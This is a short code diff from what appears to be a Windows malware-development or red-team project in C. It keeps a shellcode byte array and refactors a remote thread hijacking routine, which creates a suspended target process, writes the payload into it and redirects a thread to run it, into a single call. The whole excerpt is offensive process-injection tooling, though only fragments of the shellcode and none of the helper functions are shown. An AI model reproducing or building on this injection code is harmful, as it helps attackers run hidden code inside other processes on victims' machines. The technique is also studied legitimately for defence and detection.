@@ -17,29 +17,10 @@ int main()
   0x89, 0xe1, 0x48, 0x83, 0xec, 0x50, 0xff, 0xd7, 0x48, 0x83, 0xc4, 0x68, 0xc3 };
 
 	SIZE_T PayloadSize = sizeof(Shellcode);
-	HANDLE ProcessHandle = NULL;
-	HANDLE ThreadHandle = NULL;
-	DWORD ProcessId = 0;
-	PVOID TargetPayloadBuffer = NULL;
 
-	if (!CreateSuspendedProcess(TARGET_PROCESS, &ProcessHandle, &ThreadHandle, &ProcessId))
+	if (!RemoteThreadHijacking(Shellcode, PayloadSize))
 	{
-		WARN("Failed To Create a Suspended Process of %ls", TARGET_PROCESS);
-		PRINT_ERROR("CreateSuspendedProcess");
-		return 1;
-	}
-
-	if (!WritePayload(ProcessHandle, Shellcode, PayloadSize, &TargetPayloadBuffer))
-	{
-		WARN("Failed To Write Payload!");
-		PRINT_ERROR("WritePayload");
-		return 1;
-	}
-
-	if (!HijackRemoteThread(ThreadHandle, TargetPayloadBuffer))
-	{
-		WARN("Failed To Start Thread Execution!");
-		PRINT_ERROR("HijackRemoteThread");
+		PRINT_ERROR("RemoteThreadHijacking");
 		return 1;
 	}
 
